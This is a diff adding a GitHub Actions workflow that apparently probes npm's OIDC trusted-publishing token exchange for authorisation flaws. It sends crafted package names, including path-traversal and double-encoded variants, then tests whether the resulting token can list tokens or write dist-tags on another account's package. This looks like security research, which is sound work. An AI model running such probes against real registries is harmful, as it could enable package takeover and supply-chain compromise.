@@ -1,0 +1,43 @@
+name: pub
+on: [workflow_dispatch]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: OIDC exchange probe
+        run: |
+          set -u
+          AUD="npm:registry.npmjs.org"
+          TOK=$(curl -sSL -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$AUD" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
+          echo "=== OIDC CLAIMS ==="
+          python3 - "$TOK" <<'PY'
+          import sys,json,base64
+          p=sys.argv[1].split('.')[1]
+          p+='='*(-len(p)%4)
+          d=json.loads(base64.urlsafe_b64decode(p))
+          for k in sorted(d): print(f"  {k} = {d[k]}")
+          PY
+          echo "=== EXCHANGE MATRIX ==="
+          for P in "%40secauditb20y%2fsec-test-b1" "%40secaudita10x%2fsec-test-a1" "left-pad" \
+                   "%40SecAuditB20Y%2fsec-test-b1" "%40secauditb20y%2fsec-test-b1%2f..%2f..%2fleft-pad" \
+                   "%40secauditb20y%252fsec-test-b1" "@secauditb20y%2fsec-test-b1"; do
+            OUT=$(curl -sS -o /tmp/r.json -w '%{http_code}' -X POST \
+              -H "Authorization: Bearer $TOK" -H 'content-type: application/json' \
+              "https://registry.npmjs.org/-/npm/v1/oidc/token/exchange/package/$P")
+            echo "  $P -> $OUT $(head -c 200 /tmp/r.json | tr -d '\n' | sed 's/\("token":"npm_\)[A-Za-z0-9]*/\1REDACTED/')"
+          done
+          echo "=== SCOPE OF THE EXCHANGED TOKEN ==="
+          NPMTOK=$(curl -sS -X POST -H "Authorization: Bearer $TOK" -H 'content-type: application/json' \
+            "https://registry.npmjs.org/-/npm/v1/oidc/token/exchange/package/%40secauditb20y%2fsec-test-b1" \
+            | python3 -c 'import sys,json;print(json.load(sys.stdin).get("token",""))')
+          if [ -z "$NPMTOK" ]; then echo "  no token"; exit 0; fi
+          echo "  whoami: $(curl -sS -H "Authorization: Bearer $NPMTOK" https://registry.npmjs.org/-/whoami)"
+          echo "  tokens-list: $(curl -sS -o /dev/null -w '%{http_code}' -H "Authorization: Bearer $NPMTOK" https://registry.npmjs.org/-/npm/v1/tokens)"
+          echo "  trust-read-own(b1): $(curl -sS -o /dev/null -w '%{http_code}' -H "Authorization: Bearer $NPMTOK" https://registry.npmjs.org/-/package/%40secauditb20y%2fsec-test-b1/trust)"
+          echo "  --- can it touch a DIFFERENT package of the same npm user? ---"
+          echo "  disttag b1 (in scope): $(curl -sS -o /dev/null -w '%{http_code}' -X PUT -H "Authorization: Bearer $NPMTOK" -H 'content-type: application/json' -d '\"1.0.0\"' https://registry.npmjs.org/-/package/%40secauditb20y%2fsec-test-b1/dist-tags/oidcprobe)"
+          echo "  disttag a1 (other acct): $(curl -sS -o /dev/null -w '%{http_code}' -X PUT -H "Authorization: Bearer $NPMTOK" -H 'content-type: application/json' -d '\"1.0.0\"' https://registry.npmjs.org/-/package/%40secaudita10x%2fsec-test-a1/dist-tags/oidcprobe)"
